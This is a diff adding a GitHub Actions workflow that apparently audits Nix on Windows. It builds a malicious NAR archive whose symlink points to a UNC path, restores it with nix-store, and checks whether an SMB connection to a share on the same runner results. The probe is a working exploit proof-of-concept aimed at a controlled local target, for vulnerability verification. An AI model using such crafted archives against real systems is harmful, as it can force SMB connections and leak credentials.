@@ -1,0 +1,92 @@
+name: Windows Nix NAR UNC integration probe
+
+on:
+  workflow_dispatch:
+  push:
+    branches:
+      - audit/windows-unc-symlink-test
+    paths:
+      - ".github/workflows/windows-nix-nar-unc.yml"
+
+permissions:
+  contents: read
+
+jobs:
+  cross-build:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 90
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: audit/windows-unc-symlink-test
+      - uses: ./.github/actions/install-nix-action
+        with:
+          extra_nix_config: experimental-features = nix-command flakes
+          use_cache: true
+      - name: Build the repository's Windows Nix package
+        run: |
+          nix build --file ci/gha/tests/windows.nix crossBuild -L --out-link windows-build
+          test -d windows-build
+          find -L windows-build -maxdepth 3 -type f | head -100
+          tar -czf windows-nix-build.tar.gz -C windows-build .
+      - uses: actions/upload-artifact@v4
+        with:
+          name: windows-nix-build
+          path: windows-nix-build.tar.gz
+          if-no-files-found: error
+
+  native-restore-probe:
+    needs: cross-build
+    runs-on: windows-2022
+    timeout-minutes: 20
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          name: windows-nix-build
+      - name: Extract cross-built Nix
+        shell: pwsh
+        run: |
+          tar -xzf windows-nix-build.tar.gz -C "$env:RUNNER_TEMP"
+          Get-ChildItem "$env:RUNNER_TEMP" -Recurse -Filter nix-store.exe | Select-Object -ExpandProperty FullName
+          $exe = Get-ChildItem "$env:RUNNER_TEMP" -Recurse -Filter nix-store.exe | Select-Object -First 1
+          if (-not $exe) { throw "nix-store.exe not found in cross-build output" }
+          "NIX_STORE_EXE=$($exe.FullName)" >> $env:GITHUB_ENV
+          $env:PATH = "$($exe.DirectoryName);$env:RUNNER_TEMP;" + $env:PATH
+          & $exe.FullName --version
+      - name: Create controlled SMB share
+        shell: pwsh
+        run: |
+          $sharePath = Join-Path $env:RUNNER_TEMP "NixUncRestoreProbe"
+          New-Item -ItemType Directory -Force -Path $sharePath | Out-Null
+          Set-Content -Path (Join-Path $sharePath "marker.txt") -Value "controlled"
+          Start-Service LanmanServer
+          $share = Get-SmbShare -Name NixUncRestoreProbe -ErrorAction SilentlyContinue
+          if (-not $share) { New-SmbShare -Name NixUncRestoreProbe -Path $sharePath -FullAccess Everyone | Out-Null }
+          $unc = "\\$env:COMPUTERNAME\NixUncRestoreProbe\marker.txt"
+          "UNC_TARGET=$unc" >> $env:GITHUB_ENV
+          Write-Host "Controlled UNC target: $unc"
+      - name: Restore crafted NAR using actual nix-store executable
+        shell: pwsh
+        run: |
+          @'
+          import struct, sys, subprocess, os
+          def s(x):
+              b=x.encode("utf-8")
+              return struct.pack("<Q",len(b))+b+(b"\0"*((-len(b))%8))
+          target=os.environ["UNC_TARGET"]
+          nar=s("nix-archive-1")+s("(")+s("type")+s("symlink")+s("target")+s(target)+s(")")
+          dest=os.path.join(os.environ["RUNNER_TEMP"],"nix-nar-restore-destination")
+          exe=os.environ["NIX_STORE_EXE"]
+          p=subprocess.run([exe,"--restore",dest],input=nar,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)
+          print(p.stdout.decode(errors="replace"))
+          print("nix-store exit:",p.returncode)
+          if p.returncode != 0: sys.exit(p.returncode)
+          '@ | Set-Content -Encoding ascii "$env:RUNNER_TEMP\probe.py"
+          python "$env:RUNNER_TEMP\probe.py"
+      - name: Verify SMB session caused by Nix restore
+        shell: pwsh
+        run: |
+          Get-SmbConnection | Format-Table -AutoSize
+          $session = Get-SmbConnection | Where-Object { $_.ShareName -eq "NixUncRestoreProbe" }
+          if (-not $session) { throw "Nix restore did not establish SMB session to controlled share" }
+          Write-Host "PASS: actual nix-store NAR restore established SMB session."
